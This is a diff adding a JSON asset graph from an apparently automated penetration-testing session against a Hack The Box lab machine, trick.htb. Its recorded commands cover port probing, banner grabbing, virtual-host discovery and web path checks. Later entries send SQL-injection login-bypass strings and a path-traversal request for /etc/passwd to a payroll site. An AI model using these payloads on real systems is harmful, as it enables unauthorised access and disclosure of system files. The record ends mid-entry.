+        "source": "port:preprod-payroll.trick.htb:80:tcp",
+        "target": "service:http://preprod-payroll.trick.htb"
+      },
+      {
+        "created_at": "2026-12-12T11:07:51.098522+00:00",
+        "key": "EXPOSES_ENDPOINT",
+        "relation": "EXPOSES_ENDPOINT",
+        "source": "service:http://preprod-payroll.trick.htb",
+        "target": "endpoint:http://preprod-payroll.trick.htb/"
+      },
+      {
+        "created_at": "2026-12-12T11:08:40.364344+00:00",
+        "key": "EXPOSES_ENDPOINT",
+        "relation": "EXPOSES_ENDPOINT",
+        "source": "service:http://preprod-payroll.trick.htb",
+        "target": "endpoint:http://preprod-payroll.trick.htb/$path"
+      }
+    ],
+    "graph": {},
+    "multigraph": true,
+    "nodes": [
+      {
+        "created_at": "2026-12-12T10:28:50.434650+00:00",
+        "hostnames": [],
+        "id": "host:10.129.79.12",
+        "ip": "10.129.79.12",
+        "node_type": "Host",
+        "priority": 50.0,
+        "status": "unscanned",
+        "updated_at": "2026-12-12T12:19:41.505517+00:00"
+      },
+      {
+        "command_hash": "42a45ee34e503c3d66b824fdd006daf7",
+        "created_at": "2026-12-12T10:29:02.895326+00:00",
+        "id": "execution:42a45ee34e503c3d66b824fdd006daf7",
+        "node_type": "Execution",
+        "params": {
+          "command": "mkdir -p /home/kali/ctf/10.129.79.12"
+        },
+        "priority": 0.0,
+        "status": "scanned",
+        "target": "10.129.79.12",
+        "tool": "mkdir",
+        "updated_at": "2026-12-12T10:29:02.895326+00:00"
+      },
+      {
+        "created_at": "2026-12-12T10:45:49.684862+00:00",
+        "id": "port:10.129.79.12:22:tcp",
+        "ip": "10.129.79.12",
+        "node_type": "Port",
+        "port": 22,
+        "priority": 70.0,
+        "proto": "tcp",
+        "state": "open",
+        "status": "scanned",
+        "updated_at": "2026-12-12T10:45:49.684862+00:00"
+      },
+      {
+        "created_at": "2026-12-12T10:45:49.684898+00:00",
+        "id": "port:10.129.79.12:80:tcp",
+        "ip": "10.129.79.12",
+        "node_type": "Port",
+        "port": 80,
+        "priority": 65.0,
+        "proto": "tcp",
+        "state": "open",
+        "status": "scanned",
+        "updated_at": "2026-12-12T10:52:58.772421+00:00"
+      },
+      {
+        "command_hash": "110519592cbeabda2bc8a01de8f87c85",
+        "created_at": "2026-12-12T10:45:49.685066+00:00",
+        "id": "execution:110519592cbeabda2bc8a01de8f87c85",
+        "node_type": "Execution",
+        "params": {
+          "command": "bash -c 'for p in 21 22 80 443 445 3000 3306 5000 8080 8888; do timeout 2 bash -c \"echo >/dev/tcp/10.129.79.12/$p\" 2>/dev/null && echo OPEN:$p; done; echo probe-done'"
+        },
+        "priority": 0.0,
+        "status": "scanned",
+        "target": "10.129.79.12",
+        "tool": "bash",
+        "updated_at": "2026-12-12T10:45:49.685066+00:00"
+      },
+      {
+        "command_hash": "706a70f7ac963d75420394ac9eebf68f",
+        "created_at": "2026-12-12T10:46:11.056121+00:00",
+        "id": "execution:706a70f7ac963d75420394ac9eebf68f",
+        "node_type": "Execution",
+        "params": {
+          "command": "bash -c 'exec 3<>/dev/tcp/10.129.79.12/22 && timeout 4 head -c 120 <&3; echo; exec 3<&-'"
+        },
+        "priority": 0.0,
+        "status": "scanned",
+        "target": "10.129.79.12",
+        "tool": "bash",
+        "updated_at": "2026-12-12T10:46:11.056121+00:00"
+      },
+      {
+        "created_at": "2026-12-12T10:46:11.260934+00:00",
+        "id": "service:http://10.129.79.12",
+        "ip": "10.129.79.12",
+        "kind": "webapp",
+        "name": "http",
+        "node_type": "Service",
+        "port": 80,
+        "priority": 75.0,
+        "proto": "tcp",
+        "scheme": "http",
+        "status": "unscanned",
+        "tech_stack": [],
+        "updated_at": "2026-12-12T10:52:58.772425+00:00",
+        "url": "http://10.129.79.12"
+      },
+      {
+        "created_at": "2026-12-12T10:46:11.260968+00:00",
+        "id": "endpoint:http://10.129.79.12/",
+        "node_type": "Endpoint",
+        "path": "/",
+        "priority": 60.0,
+        "source_tool": "command_hint",
+        "status": "unscanned",
+        "updated_at": "2026-12-12T10:52:58.772340+00:00",
+        "url": "http://10.129.79.12/"
+      },
+      {
+        "command_hash": "d41391a301b059c9781ba14c3672ab2a",
+        "created_at": "2026-12-12T10:46:11.261329+00:00",
+        "id": "execution:d41391a301b059c9781ba14c3672ab2a",
+        "node_type": "Execution",
+        "params": {
+          "command": "bash -c 'curl -sS -i --max-time 8 http://10.129.79.12/ -o /tmp/root_headers.txt -D /tmp/root_headers.txt -w HTTPCODE:%{http_code} SIZE:%{size_download} REDIR:%{redirect_url}; echo; head -c 400 /tmp/root_headers.txt'"
+        },
+        "priority": 0.0,
+        "status": "scanned",
+        "target": "http://10.129.79.12/",
+        "tool": "bash",
+        "updated_at": "2026-12-12T10:46:11.261329+00:00"
+      },
+      {
+        "command_hash": "09936b19db6f3da35de022e1609f5268",
+        "created_at": "2026-12-12T10:46:31.286693+00:00",
+        "id": "execution:09936b19db6f3da35de022e1609f5268",
+        "node_type": "Execution",
+        "params": {
+          "command": "bash -c 'curl -sS --max-time 8 http://10.129.79.12/ -o /home/kali/ctf/10.129.79.12/root.html && wc -c /home/kali/ctf/10.129.79.12/root.html'"
+        },
+        "priority": 0.0,
+        "status": "scanned",
+        "target": "http://10.129.79.12/",
+        "tool": "bash",
+        "updated_at": "2026-12-12T10:46:31.286693+00:00"
+      },
+      {
+        "command_hash": "9e2b733edfc72e95cc9140af83131a55",
+        "created_at": "2026-12-12T10:47:03.202511+00:00",
+        "id": "execution:9e2b733edfc72e95cc9140af83131a55",
+        "node_type": "Execution",
+        "params": {
+          "command": "bash -c 'ls /usr/share/wordlists/ /usr/share/wordlists/dirb/ /usr/share/wordlists/seclists/ 2>/dev/null | head -60'"
+        },
+        "priority": 0.0,
+        "status": "scanned",
+        "target": "bash",
+        "tool": "bash",
+        "updated_at": "2026-12-12T10:47:03.202511+00:00"
+      },
+      {
+        "created_at": "2026-12-12T10:47:04.365114+00:00",
+        "id": "endpoint:http://10.129.79.12/$path",
+        "node_type": "Endpoint",
+        "path": "/$path",
+        "priority": 60.0,
+        "source_tool": "command_hint",
+        "status": "unscanned",
+        "updated_at": "2026-12-12T10:47:04.365114+00:00",
+        "url": "http://10.129.79.12/$path"
+      },
+      {
+        "command_hash": "4a6c2e8ad2329e8b53851d6bf4c05dac",
+        "created_at": "2026-12-12T10:47:04.365541+00:00",
+        "id": "execution:4a6c2e8ad2329e8b53851d6bf4c05dac",
+        "node_type": "Execution",
+        "params": {
+          "command": "bash -c 'for path in robots.txt sitemap.xml docs openapi.json swagger.json .git/HEAD readme.html admin console server-status .htaccess; do code=$(curl -sS -o /dev/null -w %{http_code} --max-time 5 http://10.129.79.12/$path); echo $code /$path; done'"
+        },
+        "priority": 0.0,
+        "status": "scanned",
+        "target": "http://10.129.79.12/$path);",
+        "tool": "bash",
+        "updated_at": "2026-12-12T10:47:04.365541+00:00"
+      },
+      {
+        "command_hash": "7d7aee452ca520d8b609f6573ae2d954",
+        "created_at": "2026-12-12T10:47:04.518072+00:00",
+        "id": "execution:7d7aee452ca520d8b609f6573ae2d954",
+        "node_type": "Execution",
+        "params": {
+          "command": "bash -c 'exec 3<>/dev/tcp/10.129.79.12/22; IFS= read -r -t 5 banner <&3; echo \"BANNER: $banner\"; exec 3<&-'"
+        },
+        "priority": 0.0,
+        "status": "scanned",
+        "target": "10.129.79.12",
+        "tool": "bash",
+        "updated_at": "2026-12-12T10:47:04.518072+00:00"
+      },
+      {
+        "command_hash": "874d7f3de95dbb0f3545ff0680009d68",
+        "created_at": "2026-12-12T10:47:22.804547+00:00",
+        "id": "execution:874d7f3de95dbb0f3545ff0680009d68",
+        "node_type": "Execution",
+        "params": {
+          "command": "bash -c 'ls /usr/share/wordlists/seclists/Discovery/DNS/ | head -30'"
+        },
+        "priority": 0.0,
+        "status": "scanned",
+        "target": "bash",
+        "tool": "bash",
+        "updated_at": "2026-12-12T10:47:22.804547+00:00"
+      },
+      {
+        "command_hash": "76a01ef7fab18a7f5e40b8e6e1b17b69",
+        "created_at": "2026-12-12T10:49:07.558230+00:00",
+        "id": "execution:76a01ef7fab18a7f5e40b8e6e1b17b69",
+        "node_type": "Execution",
+        "params": {
+          "command": "bash -c 'curl -sS -o /dev/null -w \"gobUA:%{http_code} %{time_total}s\\n\" --max-time 10 -A gobuster/3.8.2 http://10.129.79.12/ ; curl -sS -o /dev/null -w \"defUA:%{http_code} %{time_total}s\\n\" --max-time 10 http://10.129.79.12/'"
+        },
+        "priority": 0.0,
+        "status": "scanned",
+        "target": "http://10.129.79.12/",
+        "tool": "bash",
+        "updated_at": "2026-12-12T10:49:07.558230+00:00"
+      },
+      {
+        "command_hash": "e0fe43060bc36b8f91d760e268007fdb",
+        "created_at": "2026-12-12T10:49:07.712727+00:00",
+        "id": "execution:e0fe43060bc36b8f91d760e268007fdb",
+        "node_type": "Execution",
+        "params": {
+          "command": "bash -c 'curl -sS -o /tmp/vh_test.html -w \"HOST:test code:%{http_code} size:%{size_download}\\n\" --max-time 10 -H \"Host: test\" http://10.129.79.12/ ; head -c 300 /tmp/vh_test.html'"
+        },
+        "priority": 0.0,
+        "status": "scanned",
+        "target": "http://10.129.79.12/",
+        "tool": "bash",
+        "updated_at": "2026-12-12T10:49:07.712727+00:00"
+      },
+      {
+        "command_hash": "e632f26367c9ec4f2b4c69a1ae3a429f",
+        "created_at": "2026-12-12T10:50:02.306781+00:00",
+        "id": "execution:e632f26367c9ec4f2b4c69a1ae3a429f",
+        "node_type": "Execution",
+        "params": {
+          "command": "bash -c 'ss -tlnp 2>/dev/null | head -25'"
+        },
+        "priority": 0.0,
+        "status": "scanned",
+        "target": "bash",
+        "tool": "bash",
+        "updated_at": "2026-12-12T10:50:02.306781+00:00"
+      },
+      {
+        "command_hash": "04ebf3973e2f1a822260b1a2ff706c49",
+        "created_at": "2026-12-12T10:50:02.467149+00:00",
+        "id": "execution:04ebf3973e2f1a822260b1a2ff706c49",
+        "node_type": "Execution",
+        "params": {
+          "command": "bash -c 'find /home/kali /opt /usr/local -maxdepth 4 \\( -iname \"*roe*\" -o -iname \"*asset_graph*\" \\) 2>/dev/null | head -20'"
+        },
+        "priority": 0.0,
+        "status": "scanned",
+        "target": "bash",
+        "tool": "bash",
+        "updated_at": "2026-12-12T10:50:02.467149+00:00"
+      },
+      {
+        "command_hash": "1458bd5833f06ed83d1382b6677d3c44",
+        "created_at": "2026-12-12T10:50:04.388627+00:00",
+        "id": "execution:1458bd5833f06ed83d1382b6677d3c44",
+        "node_type": "Execution",
+        "params": {
+          "command": "bash -c 'for h in intranet admin portal dev staging git api app mail web dashboard news internal staff corp htb; do s=$(curl -sS -o /dev/null -w %{size_download} --max-time 8 -H \"Host: $h.htb\" http://10.129.79.12/); echo \"$h.htb -> $s\"; done'"
+        },
+        "priority": 0.0,
+        "status": "scanned",
+        "target": "http://10.129.79.12/);",
+        "tool": "bash",
+        "updated_at": "2026-12-12T10:50:04.388627+00:00"
+      },
+      {
+        "command_hash": "63783834ac51b9a21c8c50737d93d209",
+        "created_at": "2026-12-12T10:52:01.677731+00:00",
+        "id": "execution:63783834ac51b9a21c8c50737d93d209",
+        "node_type": "Execution",
+        "params": {
+          "command": "bash -c 'ls /home/kali/GraphHound/ /home/kali/GraphHound/script/ 2>/dev/null | head -40'"
+        },
+        "priority": 0.0,
+        "status": "scanned",
+        "target": "bash",
+        "tool": "bash",
+        "updated_at": "2026-12-12T10:52:01.677731+00:00"
+      },
+      {
+        "command_hash": "37f96da4f2cc7b61138ab3d643455af9",
+        "created_at": "2026-12-12T10:52:55.229999+00:00",
+        "id": "execution:37f96da4f2cc7b61138ab3d643455af9",
+        "node_type": "Execution",
+        "params": {
+          "command": "bash -c 'for p in 22 80; do timeout 6 bash -c \"echo >/dev/tcp/10.129.79.12/$p\" 2>/dev/null && echo CONNECT_OK:$p || echo CONNECT_FAIL:$p; done'"
+        },
+        "priority": 0.0,
+        "status": "scanned",
+        "target": "10.129.79.12",
+        "tool": "bash",
+        "updated_at": "2026-12-12T10:52:55.229999+00:00"
+      },
+      {
+        "created_at": "2026-12-12T10:52:58.772388+00:00",
+        "id": "endpoint:http://10.129.79.12/css/styles.css",
+        "node_type": "Endpoint",
+        "path": "/css/styles.css",
+        "priority": 60.0,
+        "source_tool": "command_hint",
+        "status": "unscanned",
+        "updated_at": "2026-12-12T10:52:58.772388+00:00",
+        "url": "http://10.129.79.12/css/styles.css"
+      },
+      {
+        "created_at": "2026-12-12T10:52:58.772436+00:00",
+        "id": "endpoint:http://10.129.79.12/js/scripts.js",
+        "node_type": "Endpoint",
+        "path": "/js/scripts.js",
+        "priority": 60.0,
+        "source_tool": "command_hint",
+        "status": "unscanned",
+        "updated_at": "2026-12-12T10:52:58.772436+00:00",
+        "url": "http://10.129.79.12/js/scripts.js"
+      },
+      {
+        "command_hash": "ab3c9de219f8f395e5ba2fe3c0a6612a",
+        "created_at": "2026-12-12T10:52:58.772778+00:00",
+        "id": "execution:ab3c9de219f8f395e5ba2fe3c0a6612a",
+        "node_type": "Execution",
+        "params": {
+          "command": "bash -c 'curl -sS -o /dev/null -w \"req1:%{http_code}/%{time_total}s\\n\" --max-time 8 http://10.129.79.12/ -o /dev/null -w \"req2:%{http_code}/%{time_total}s\\n\" --max-time 8 http://10.129.79.12/css/styles.css -o /dev/null -w \"req3:%{http_code}/%{time_total}s\\n\" --max-time 8 http://10.129.79.12/js/scripts.js'"
+        },
+        "priority": 0.0,
+        "status": "scanned",
+        "target": "http://10.129.79.12/",
+        "tool": "bash",
+        "updated_at": "2026-12-12T10:52:58.772778+00:00"
+      },
+      {
+        "command_hash": "7aa1ac7fca9383f45b0cc2db6b7bccc4",
+        "created_at": "2026-12-12T10:54:51.634361+00:00",
+        "id": "execution:7aa1ac7fca9383f45b0cc2db6b7bccc4",
+        "node_type": "Execution",
+        "params": {
+          "command": "python3 /home/kali/ctf/10.129.79.12/vhsweep.py 10.129.79.12 /usr/share/wordlists/seclists/Discovery/DNS/namelist.txt --start 0 --end 600 --max-seconds 150"
+        },
+        "priority": 0.0,
+        "status": "scanned",
+        "target": "10.129.79.12",
+        "tool": "python3",
+        "updated_at": "2026-12-12T10:54:51.634361+00:00"
+      },
+      {
+        "command_hash": "b4d2b858035601b019789690d1b43c4b",
+        "created_at": "2026-12-12T10:57:37.849199+00:00",
+        "id": "execution:b4d2b858035601b019789690d1b43c4b",
+        "node_type": "Execution",
+        "params": {
+          "command": "python3 /home/kali/ctf/10.129.79.12/vhsweep.py 10.129.79.12 /usr/share/wordlists/seclists/Discovery/DNS/namelist.txt --start 600 --end 1720 --max-seconds 150"
+        },
+        "priority": 0.0,
+        "status": "scanned",
+        "target": "10.129.79.12",
+        "tool": "python3",
+        "updated_at": "2026-12-12T10:57:37.849199+00:00"
+      },
+      {
+        "command_hash": "c6d62433e989fcbe7fc96abae77b3c67",
+        "created_at": "2026-12-12T10:58:09.928264+00:00",
+        "id": "execution:c6d62433e989fcbe7fc96abae77b3c67",
+        "node_type": "Execution",
+        "params": {
+          "command": "python3 /home/kali/ctf/10.129.79.12/vhsweep.py 10.129.79.12 /usr/share/wordlists/seclists/Discovery/DNS/namelist.txt --start 1459 --end 1720 --max-seconds 150"
+        },
+        "priority": 0.0,
+        "status": "scanned",
+        "target": "10.129.79.12",
+        "tool": "python3",
+        "updated_at": "2026-12-12T10:58:09.928264+00:00"
+      },
+      {
+        "command_hash": "b1e3e37ef2b6df68d698a5536fee4a31",
+        "created_at": "2026-12-12T11:00:54.235393+00:00",
+        "id": "execution:b1e3e37ef2b6df68d698a5536fee4a31",
+        "node_type": "Execution",
+        "params": {
+          "command": "python3 /home/kali/ctf/10.129.79.12/vhsweep.py 10.129.79.12 /usr/share/wordlists/seclists/Discovery/DNS/subdomains-top1million-5000.txt --start 0 --end 2500 --max-seconds 150"
+        },
+        "priority": 0.0,
+        "status": "scanned",
+        "target": "10.129.79.12",
+        "tool": "python3",
+        "updated_at": "2026-12-12T11:00:54.235393+00:00"
+      },
+      {
+        "command_hash": "fc2c23c4bfd0b143925a800a80d90875",
+        "created_at": "2026-12-12T11:02:14.856797+00:00",
+        "id": "execution:fc2c23c4bfd0b143925a800a80d90875",
+        "node_type": "Execution",
+        "params": {
+          "command": "python3 /home/kali/ctf/10.129.79.12/vhsweep.py 10.129.79.12 /usr/share/wordlists/seclists/Discovery/DNS/subdomains-top1million-5000.txt --start 625 --end 1875 --max-seconds 150 --reconnects 25"
+        },
+        "priority": 0.0,
+        "status": "scanned",
+        "target": "10.129.79.12",
+        "tool": "python3",
+        "updated_at": "2026-12-12T11:02:14.856797+00:00"
+      },
+      {
+        "command_hash": "26f86ed281aa224b25020a253fdef49f",
+        "created_at": "2026-12-12T11:04:54.520089+00:00",
+        "id": "execution:26f86ed281aa224b25020a253fdef49f",
+        "node_type": "Execution",
+        "params": {
+          "command": "python3 /home/kali/ctf/10.129.79.12/vhsweep.py 10.129.79.12 /usr/share/wordlists/seclists/Discovery/DNS/subdomains-top1million-5000.txt --start 1875 --end 3125 --max-seconds 150 --reconnects 25"
+        },
+        "priority": 0.0,
+        "status": "scanned",
+        "target": "10.129.79.12",
+        "tool": "python3",
+        "updated_at": "2026-12-12T11:04:54.520089+00:00"
+      },
+      {
+        "command_hash": "c40f15e5fc0a352ecab4152a532b7d3a",
+        "created_at": "2026-12-12T11:05:41.649988+00:00",
+        "id": "execution:c40f15e5fc0a352ecab4152a532b7d3a",
+        "node_type": "Execution",
+        "params": {
+          "command": "bash -c 'grep -i trick /etc/hosts; echo ---; wc -l /home/kali/htb.txt; head -20 /home/kali/htb.txt'"
+        },
+        "priority": 0.0,
+        "status": "scanned",
+        "target": "bash",
+        "tool": "bash",
+        "updated_at": "2026-12-12T11:05:41.649988+00:00"
+      },
+      {
+        "created_at": "2026-12-12T11:05:41.805667+00:00",
+        "hostnames": [],
+        "id": "host:trick.htb",
+        "ip": "trick.htb",
+        "node_type": "Host",
+        "priority": 50.0,
+        "status": "unscanned",
+        "updated_at": "2026-12-12T11:06:16.973770+00:00"
+      },
+      {
+        "created_at": "2026-12-12T11:05:41.805682+00:00",
+        "id": "port:trick.htb:80:tcp",
+        "ip": "trick.htb",
+        "node_type": "Port",
+        "port": 80,
+        "priority": 65.0,
+        "proto": "tcp",
+        "state": "open",
+        "status": "scanned",
+        "updated_at": "2026-12-12T11:06:16.973775+00:00"
+      },
+      {
+        "created_at": "2026-12-12T11:05:41.805697+00:00",
+        "id": "service:http://trick.htb",
+        "ip": "trick.htb",
+        "kind": "webapp",
+        "name": "http",
+        "node_type": "Service",
+        "port": 80,
+        "priority": 75.0,
+        "proto": "tcp",
+        "scheme": "http",
+        "status": "unscanned",
+        "tech_stack": [],
+        "updated_at": "2026-12-12T11:06:16.973780+00:00",
+        "url": "http://trick.htb"
+      },
+      {
+        "created_at": "2026-12-12T11:05:41.805729+00:00",
+        "id": "endpoint:http://trick.htb/",
+        "node_type": "Endpoint",
+        "path": "/",
+        "priority": 60.0,
+        "source_tool": "command_hint",
+        "status": "unscanned",
+        "updated_at": "2026-12-12T11:06:16.973795+00:00",
+        "url": "http://trick.htb/"
+      },
+      {
+        "command_hash": "465e7035af1ba799240dfc880b44e61d",
+        "created_at": "2026-12-12T11:05:41.806309+00:00",
+        "id": "execution:465e7035af1ba799240dfc880b44e61d",
+        "node_type": "Execution",
+        "params": {
+          "command": "bash -c 'curl -sS -o /tmp/trick_root.html -D /tmp/trick_headers.txt -w \"code:%{http_code} size:%{size_download}\\n\" --max-time 10 http://trick.htb/ ; head -20 /tmp/trick_headers.txt'"
+        },
+        "priority": 0.0,
+        "status": "scanned",
+        "target": "http://trick.htb/",
+        "tool": "bash",
+        "updated_at": "2026-12-12T11:05:41.806309+00:00"
+      },
+      {
+        "command_hash": "f578bd05a21c7dd6248806083a1fb123",
+        "created_at": "2026-12-12T11:06:07.413825+00:00",
+        "id": "execution:f578bd05a21c7dd6248806083a1fb123",
+        "node_type": "Execution",
+        "params": {
+          "additional_args": "-t 10 --timeout 20s --no-error",
+          "mode": "vhost",
+          "url": "http://trick.htb",
+          "wordlist": "/home/kali/htb.txt"
+        },
+        "priority": 0.0,
+        "status": "scanned",
+        "target": "http://trick.htb",
+        "tool": "gobuster",
+        "updated_at": "2026-12-12T11:06:07.413825+00:00"
+      },
+      {
+        "content_length": 9546,
+        "created_at": "2026-12-12T11:06:16.973907+00:00",
+        "id": "endpoint:http://trick.htb/preprod-payroll.trick.htb",
+        "node_type": "Endpoint",
+        "path": "/preprod-payroll.trick.htb",
+        "priority": 60.0,
+        "source_tool": "gobuster",
+        "status": "unscanned",
+        "status_code": 302,
+        "updated_at": "2026-12-12T11:06:16.973907+00:00",
+        "url": "http://trick.htb/preprod-payroll.trick.htb"
+      },
+      {
+        "command_hash": "09f51754d4945a5db9c8bb6c24729c6c",
+        "created_at": "2026-12-12T11:06:16.974166+00:00",
+        "id": "execution:09f51754d4945a5db9c8bb6c24729c6c",
+        "node_type": "Execution",
+        "params": {
+          "additional_args": "-t 10 --timeout 20s --no-error --append-domain",
+          "mode": "vhost",
+          "url": "http://trick.htb",
+          "wordlist": "/home/kali/htb.txt"
+        },
+        "priority": 0.0,
+        "status": "scanned",
+        "target": "http://trick.htb",
+        "tool": "gobuster",
+        "updated_at": "2026-12-12T11:06:16.974166+00:00"
+      },
+      {
+        "created_at": "2026-12-12T11:07:51.098460+00:00",
+        "hostnames": [],
+        "id": "host:preprod-payroll.trick.htb",
+        "ip": "preprod-payroll.trick.htb",
+        "node_type": "Host",
+        "priority": 50.0,
+        "status": "unscanned",
+        "updated_at": "2026-12-12T11:08:40.364284+00:00"
+      },
+      {
+        "created_at": "2026-12-12T11:07:51.098473+00:00",
+        "id": "port:preprod-payroll.trick.htb:80:tcp",
+        "ip": "preprod-payroll.trick.htb",
+        "node_type": "Port",
+        "port": 80,
+        "priority": 65.0,
+        "proto": "tcp",
+        "state": "open",
+        "status": "scanned",
+        "updated_at": "2026-12-12T11:08:40.364298+00:00"
+      },
+      {
+        "created_at": "2026-12-12T11:07:51.098487+00:00",
+        "id": "service:http://preprod-payroll.trick.htb",
+        "ip": "preprod-payroll.trick.htb",
+        "kind": "webapp",
+        "name": "http",
+        "node_type": "Service",
+        "port": 80,
+        "priority": 75.0,
+        "proto": "tcp",
+        "scheme": "http",
+        "status": "unscanned",
+        "tech_stack": [],
+        "updated_at": "2026-12-12T11:08:40.364308+00:00",
+        "url": "http://preprod-payroll.trick.htb"
+      },
+      {
+        "created_at": "2026-12-12T11:07:51.098516+00:00",
+        "id": "endpoint:http://preprod-payroll.trick.htb/",
+        "node_type": "Endpoint",
+        "path": "/",
+        "priority": 60.0,
+        "source_tool": "generic",
+        "status": "unscanned",
+        "updated_at": "2026-12-12T11:07:51.098755+00:00",
+        "url": "http://preprod-payroll.trick.htb/"
+      },
+      {
+        "created_at": "2026-12-12T11:08:40.364336+00:00",
+        "id": "endpoint:http://preprod-payroll.trick.htb/$path",
+        "node_type": "Endpoint",
+        "path": "/$path",
+        "priority": 60.0,
+        "source_tool": "command_hint",
+        "status": "unscanned",
+        "updated_at": "2026-12-12T11:08:40.364336+00:00",
+        "url": "http://preprod-payroll.trick.htb/$path"
+      },
+      {
+        "command_hash": "7719ee28707b907fe2e21498d39e437a",
+        "created_at": "2026-12-12T11:08:40.364749+00:00",
+        "id": "execution:7719ee28707b907fe2e21498d39e437a",
+        "node_type": "Execution",
+        "params": {
+          "command": "bash -c 'for path in robots.txt sitemap.xml .git/HEAD docs admin readme.html server-status; do code=$(curl -sS -o /dev/null -w %{http_code} --max-time 8 http://preprod-payroll.trick.htb/$path); echo $code /$path; done'"
+        },
+        "priority": 0.0,
+        "status": "scanned",
+        "target": "http://preprod-payroll.trick.htb/$path);",
+        "tool": "bash",
+        "updated_at": "2026-12-12T11:08:40.364749+00:00"
+      },
+      {
+        "command_hash": "f949e7192a8d74601f0f5022d7b731f6",
+        "created_at": "2026-12-12T11:09:19.194740+00:00",
+        "id": "execution:f949e7192a8d74601f0f5022d7b731f6",
+        "node_type": "Execution",
+        "params": {
+          "command": "python3 /home/kali/ctf/10.129.79.12/grab.py 10.129.79.12 preprod-payroll.trick.htb /home/kali/ctf/10.129.79.12/payroll 100 / /login.php /robots.txt /index.php"
+        },
+        "priority": 0.0,
+        "status": "scanned",
+        "target": "10.129.79.12",
+        "tool": "python3",
+        "updated_at": "2026-12-12T11:09:19.194740+00:00"
+      },
+      {
+        "command_hash": "0f33704b8f8c3e97b0f0edb26442be3e",
+        "created_at": "2026-12-12T11:13:27.700555+00:00",
+        "id": "execution:0f33704b8f8c3e97b0f0edb26442be3e",
+        "node_type": "Execution",
+        "params": {
+          "command": "python3 /home/kali/ctf/10.129.79.12/probe.py 10.129.79.12 preprod-payroll.trick.htb /home/kali/ctf/10.129.79.12/payroll 140 300 GET /ajax.php GET /ajax.php?action=save_employee GET /ajax.php?action=delete_employee POST /ajax.php?action=login:username=admin&password=admin POST /ajax.php?action=login:username=admin%27+OR+1%3D1--+-&password=x POST /ajax.php?action=login:username=%27+OR+1%3D1--+-&password=x GET /index.php?page=../../../../../../etc/passwd"
+        },
+        "priority": 0.0,
+        "status": "scanned",
+        "target": "10.129.79.12",
+        "tool": "python3",
+        "updated_at": "2026-12-12T11:13:27.700555+00:00"
+      },
+      {
+        "command_hash": "dbb2f1f434b6e9bfeae89e6d40a06ec9",
+        "created_at": "2026-12-12T11:16:46.576307+00:00",
+        "id": "execution:dbb2f1f434b6e9bfeae89e6d40a06ec9",
+        "node_type": "Execution",
+        "params": {
+          "command": "bash -c 'python3 /home/kali/ctf/10.129.79.12/probe.py 10.129.79.12 preprod-payroll.trick.htb /home/kali/ctf/10.129.79.12/payroll 140 200 \"POST /ajax.php?action=login:username=admin&password=admin\" \"POST /ajax.php?action=login:username=admin%27+OR+1%3D1--+-&password=x\" \"GET /ajax.php?action=delete_employee&id=99999\" \"GET /index.php?page=home\"; echo ===TRAVERSAL===; cat \"/home/kali/ctf/10.129.79.12/payroll/GET__index.php_page_.._.._.._.._.._.._etc_passwd.body\" | head -30'"
+        },
+        "priority": 0.0,
+        "status": "scanned",
+        "target": "10.129.79.12",
+        "tool": "bash",
+        "updated_at": "2026-12-12T11:16:46.576307+00:00"
+      },
+      {
+        "command_hash": "8733d958c51d31d1a14c1b938b948767",
+        "created_at": "2026-12-12T11:18:24.206568+00:00",
+        "id": "execution:8733d958c51d31d1a14c1b938b948767",
+        "node_type": "Execution",
+        "params": {
+          "command": "python3 /home/kali/ctf/10.129.79.12/probe.py 10.129.79.12 preprod-payroll.trick.htb /home/kali/ctf/10.129.79.12/payroll 140 150 /home/kali/ctf/10.129.79.12/specs1.txt"
+        },
+        "priority": 0.0,
+        "status": "scanned",
+        "target": "10.129.79.12",
+        "tool": "python3",
+        "updated_at": "2026-12-12T11:18:24.206568+00:00"
+      },
+      {
+        "command_hash": "3250ce1c3632d3fc8477d2d9f023aa53",
+        "created_at": "2026-12-12T11:20:40.327630+00:00",
+        "id": "execution:3250ce1c3632d3fc8477d2d9f023aa53",
+        "node_type": "Execution",
+        "params": {
+          "command": "python3 /home/kali/ctf/10.129.79.12/probe.py 10.129.79.12 preprod-payroll.trick.htb /home/kali/ctf/10.129.79.12/payroll 140 120 /home/kali/ctf/10.129.79.12/specs2.txt"
+        },
+        "priority": 0.0,
+        "status": "scanned",
+        "target": "10.129.79.12",
+        "tool": "python3",
+        "updated_at": "2026-12-12T11:20:40.327630+00:00"
+      },
+      {
+        "command_hash": "d1b9626fab3a8741f472b3db3d734192",
+        "created_at": "2026-12-12T11:21:19.781878+00:00",
+        "id": "execution:d1b9626fab3a8741f472b3db3d734192",
+        "node_type": "Execution",
+        "params": {
+          "command": "python3 /home/kali/ctf/10.129.79.12/probe.py 10.129.79.12 preprod-payroll.trick.htb /home/kali/ctf/10.129.79.12/payroll 140 150 /home/kali/ctf/10.129.79.12/specs3.txt"
+        },
+        "priority": 0.0,
+        "status": "scanned",
+        "target": "10.129.79.12",
+        "tool": "python3",
+        "updated_at": "2026-12-12T11:21:19.781878+00:00"
+      },
+      {
+        "command_hash": "ac29b83b1eb0ba95352cd2e6ad980ffa",
+        "created_at": "2026-12-12T11:21:54.950482+00:00",
+        "id": "execution:ac29b83b1eb0ba95352cd2e6ad980ffa",
+        "node_type": "Execution",
+        "params": {
+          "command": "python3 /home/kali/ctf/10.129.79.12/probe.py 10.129.79.12 preprod-payroll.trick.htb /home/kali/ctf/10.129.79.12/payroll 140 400 /home/kali/ctf/10.129.79.12/specs4.txt"
+        },
+        "priority": 0.0,
+        "status": "scanned",
+        "target": "10.129.79.12",
+        "tool": "python3",
+        "updated_at": "2026-12-12T11:21:54.950482+00:00"
+      },
+      {
+        "command_hash": "31115f05928a806979c204803ace1803",
+        "created_at": "2026-12-12T11:24:30.378297+00:00",
+        "id": "execution:31115f05928a806979c204803ace1803",
+        "node_type": "Execution",
+        "params": {
+          "command": "python3 /home/kali/ctf/10.129.79.12/probe.py 10.129.79.12 preprod-payroll.trick.htb /home/kali/ctf/10.129.79.12/payroll 140 200 /home/kali/ctf/10.129.79.12/specs5.txt"
+        },
+        "priority": 0.0,
+        "status": "scanned",
+        "target": "10.129.79.12",
+        "tool": "python3",
+        "updated_at": "2026-12-12T11:24:30.378297+00:00"
+      },
+      {
+        "command_hash": "75dcd6402269bcc127ed29eaca8b7740",
+        "created_at": "2026-12-12T11:25:46.041803+00:00",
+        "id": "execution:75dcd6402269bcc127ed29eaca8b7740",
+        "node_type": "Execution",
+        "params": {
